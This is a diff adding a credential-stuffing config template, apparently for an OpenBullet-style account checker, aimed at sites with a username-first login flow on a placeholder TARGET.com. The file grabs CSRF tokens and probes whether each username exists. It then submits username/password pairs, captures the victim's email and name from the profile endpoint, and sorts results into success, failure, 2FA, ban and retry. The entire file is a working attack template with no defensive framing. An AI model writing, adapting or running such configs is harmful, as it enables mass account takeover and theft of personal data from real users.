@@ -1,0 +1,72 @@
+# ============================================
+# Multi-Step Login Template
+# ============================================
+# Target: Sites with username-first flow
+# Type: Username check, then password
+# ============================================
+
+# Step 1: Get initial page (cookies/tokens)
+REQUEST GET "https://TARGET.com/login"
+  HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+  HEADER "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"
+
+# Parse any initial tokens
+PARSE "<SOURCE>" LR "csrf\" value=\"" "\"" -> VAR "CSRF"
+
+# Step 2: Submit username/email first
+REQUEST POST "https://TARGET.com/api/auth/check-user"
+  HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+  HEADER "Accept: application/json"
+  HEADER "Content-Type: application/json"
+  HEADER "Origin: https://TARGET.com"
+  HEADER "Referer: https://TARGET.com/login"
+  CONTENT "{\"email\":\"<USER>\"}"
+
+# Check if user exists
+IF "<SOURCE>" Contains "user_not_found"
+  # Early exit for non-existent users
+ELSE
+  # Parse session/flow ID for next step
+  PARSE "<SOURCE>" Json "$.flow_id" -> VAR "FLOW_ID"
+  PARSE "<SOURCE>" Json "$.session_id" -> VAR "SESSION_ID"
+  
+  # Step 3: Submit password
+  REQUEST POST "https://TARGET.com/api/auth/authenticate"
+    HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+    HEADER "Accept: application/json"
+    HEADER "Content-Type: application/json"
+    HEADER "Origin: https://TARGET.com"
+    HEADER "Referer: https://TARGET.com/login"
+    CONTENT "{\"email\":\"<USER>\",\"password\":\"<PASS>\",\"flow_id\":\"<FLOW_ID>\"}"
+  
+  # Parse auth result
+  PARSE "<SOURCE>" Json "$.access_token" -> VAR "TOKEN"
+  
+  # Step 4: Fetch profile data if successful
+  IF "<TOKEN>" DoesNotContain ""
+    REQUEST GET "https://TARGET.com/api/user/profile"
+      HEADER "Authorization: Bearer <TOKEN>"
+      HEADER "Accept: application/json"
+    
+    PARSE "<SOURCE>" Json "$.email" -> CAP "Email"
+    PARSE "<SOURCE>" Json "$.name" -> CAP "Name"
+  ENDIF
+ENDIF
+
+# Step 5: Determine result
+KEYCHECK
+  KEYCHAIN SUCCESS OR
+    KEY "<SOURCE>" Contains "access_token"
+    KEY "<SOURCE>" Contains "authenticated"
+  KEYCHAIN FAILURE OR
+    KEY "<SOURCE>" Contains "user_not_found"
+    KEY "<SOURCE>" Contains "invalid_password"
+    KEY "<SOURCE>" Contains "incorrect"
+  KEYCHAIN CUSTOM "2FA" OR
+    KEY "<SOURCE>" Contains "mfa_required"
+    KEY "<SOURCE>" Contains "2fa"
+  KEYCHAIN BAN OR
+    KEY "<RESPONSECODE>" EqualTo "403"
+    KEY "<SOURCE>" Contains "locked"
+  KEYCHAIN RETRY OR
+    KEY "<RESPONSECODE>" EqualTo "429"
